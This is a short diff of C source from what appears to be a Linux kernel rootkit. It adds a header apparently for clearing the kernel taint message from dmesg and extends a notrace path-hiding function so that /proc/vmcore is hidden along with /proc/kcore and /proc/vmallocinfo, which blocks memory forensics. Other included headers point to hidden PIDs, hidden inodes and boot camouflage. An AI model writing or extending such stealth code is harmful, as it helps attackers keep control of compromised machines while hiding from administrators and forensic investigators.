@@ -6,6 +6,7 @@
 #include "../include/hiding_stat.h"
 #include "../include/nch_portable.h"
 #include "../include/hidden_inodes.h"
+#include "../include/clear_taint_dmesg.h"
 #include "../include/hidden_pids.h"
 #include "../include/hiding_directory_def.h"
 #include "../include/boot_camouflage.h"
@@ -79,7 +80,7 @@ static notrace bool hide_path_str(const char *buf, bool unlocked)
     int i, pid;
 
     /*
-     * Whole-file secrets: /proc/kcore and /proc/vmallocinfo.
+     * Whole-file secrets: /proc/kcore, /proc/vmallocinfo, /proc/vmcore.
      *
      * This function only ever sees a path string, so the test is name plus
      * context, not inode. The inode form lives on the open side
@@ -92,7 +93,7 @@ static notrace bool hide_path_str(const char *buf, bool unlocked)
     {
         const char *bn2 = strrchr(buf, '/');
         const char *base = bn2 ? bn2 + 1 : buf;
-        if (strcmp(base, "kcore") == 0 || strcmp(base, "vmallocinfo") == 0) {
+        if (nch_proc_secret_name(base)) {
             /* Only the procfs entries, not same-named files elsewhere: the
              * canonical form carries the mount path, so /tmp/x/kcore stays
              * readable. A /dev/core literal used to sit here and was dead
